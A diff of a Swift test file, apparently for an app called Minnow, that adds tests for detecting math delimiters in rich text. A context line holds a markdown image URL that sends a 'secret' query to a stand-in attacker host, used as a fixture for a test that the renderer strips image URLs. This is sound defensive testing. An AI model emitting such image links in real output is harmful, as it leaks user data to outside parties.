@@ -221,6 +221,20 @@ extension MinnowTests {
     }
 
     // MARK: - Markdown block parsing
+
+    @Test(arguments: [
+        #"Inline \(x\) math"#, #"Display \[x\] math"#, "Block $$x$$ math", "Inline $x$ math",
+        #"\begin{aligned}x\end{aligned}"#, "Überschuss 日本語 $x$"
+    ])
+    func everyMathFormSurvivesTheDelimiterPrecheck(text: String) {
+        #expect(RichTextFeatureDetector.requiresAdvancedRendering(text))
+    }
+
+    @Test(arguments: ["", "Plain prose.", "```swift\nlet x = 1\n```", "Costs $5 and $10", #"`\(x\)`"#])
+    func textWithoutMathStaysNative(text: String) {
+        #expect(!RichTextFeatureDetector.requiresAdvancedRendering(text))
+    }
+
     @Test func nativeRendererReducesImagesToAltTextWithoutTheirURL() {
         let inline = "![tracking pixel](https://attacker.example/pixel?q=secret)"
         let sanitized = MarkdownInlineRenderer.sanitizedSource(inline)
